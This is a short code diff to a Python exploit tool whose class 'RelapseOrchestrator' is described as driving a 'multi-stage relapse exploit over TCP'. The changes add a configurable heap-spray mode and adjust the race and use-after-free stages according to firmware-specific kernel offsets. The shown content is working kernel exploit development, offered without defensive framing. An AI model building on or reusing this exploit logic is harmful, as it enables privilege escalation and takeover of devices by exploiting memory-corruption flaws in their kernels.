@@ -97,7 +97,8 @@ def _patch_post_esc(bin_data):
 class RelapseOrchestrator(RelapseStageMixin):
     """Drives the multi-stage relapse exploit over TCP."""
 
-    def __init__(self, conn, N, LC, LK_base, kernel_base, fw, ko):
+    def __init__(self, conn, N, LC, LK_base, kernel_base, fw, ko,
+                 spray_mode=None):
         self.conn = conn
         self.N = N
         self.LC = LC
@@ -111,6 +112,8 @@ class RelapseOrchestrator(RelapseStageMixin):
             raise ValueError(f'No relapse offsets for firmware {fw}')
         self.ro = ro
         self.tune = dict(RELAPSE_TUNE)
+        if spray_mode is not None:
+            self.tune['spray_mode'] = spray_mode
         required = (ro['oid_original_kind'] >> 24) - (ro['oid_writable_kind'] >> 24)
         min_waiters = required + 2
         if self.tune['waiters'] < min_waiters:
@@ -990,8 +993,10 @@ class RelapseOrchestrator(RelapseStageMixin):
             self._send_chain(chain)
             _recv_exact(self.conn, 4)
 
+            needs_churn = (required_decrements <= 1)
             chain = self.stage_race_fire(group_count,
-                                         uaf_only=use_sendmsg)
+                                         uaf_only=(use_sendmsg and not needs_churn),
+                                         skip_aio_spray=use_sendmsg)
             self._send_chain(chain)
             rv_data = _recv_exact(self.conn, 8)
             wait_rv = struct.unpack_from('<i', rv_data, 0)[0]
